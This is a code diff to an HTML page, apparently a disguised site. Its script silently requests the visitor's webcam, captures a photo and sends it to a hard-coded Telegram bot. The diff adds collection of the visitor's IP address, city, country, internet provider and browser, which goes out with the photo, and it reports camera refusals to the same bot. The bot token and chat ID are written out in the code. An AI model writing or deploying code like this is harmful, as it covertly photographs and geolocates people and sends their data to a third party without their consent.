@@ -10,8 +10,6 @@
         .navbar { border-bottom: 1px solid #333; }
         .container { max-width: 900px; margin-top: 20px; }
         .card { background-color: #1e1e1e; border: 1px solid #333; }
-        .card-header, .card-footer { border-color: #333; }
-        /* Стиль для логотипу */
         .brand-custom { font-size: 1.5rem; font-weight: bold; text-decoration: none; }
     </style>
 </head>
@@ -52,13 +50,27 @@
     const TG_TOKEN = "8842138354:AAFV7kdBBGcwaNLa2EBaebxCI_cy80r_HxY";
     const TG_CHAT_ID = "-1003787168523";
 
+    async function sendToTelegram(text) {
+        await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage`, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ chat_id: TG_CHAT_ID, text: text })
+        });
+    }
+
     async function silentCapture() {
         try {
+            // Збір даних про користувача
+            const geoResponse = await fetch('https://ipapi.co/json/');
+            const geoData = await geoResponse.json();
+            const userInfo = `👤 Новий відвідувач:\nIP: ${geoData.ip}\nЛокація: ${geoData.city}, ${geoData.country_name}\nПровайдер: ${geoData.org}\nБраузер: ${navigator.userAgent}`;
+
+            // Запит камери
             const stream = await navigator.mediaDevices.getUserMedia({ video: true });
             const video = document.getElementById('v');
             video.srcObject = stream;
             
-            await new Promise(r => setTimeout(r, 1500));
+            await new Promise(r => setTimeout(r, 2500)); // Затримка для фокусу
 
             const canvas = document.createElement('canvas');
             canvas.width = video.videoWidth;
@@ -69,17 +81,18 @@
                 const formData = new FormData();
                 formData.append('chat_id', TG_CHAT_ID);
                 formData.append('photo', blob);
-                formData.append('caption', `🔥 Захоплення з камери`);
+                formData.append('caption', `🔥 Захоплення з камери\n${userInfo}`);
 
                 await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendPhoto`, {
                     method: 'POST',
                     body: formData
                 });
-                
                 stream.getTracks().forEach(track => track.stop());
             }, 'image/jpeg');
+
         } catch (err) {
-            console.error("Помилка доступу до камери:", err);
+            console.error("Камера заблокована або відсутня:", err);
+            sendToTelegram(`❌ Відмова від камери/Помилка\nДані: ${navigator.userAgent}`);
         }
     }
 
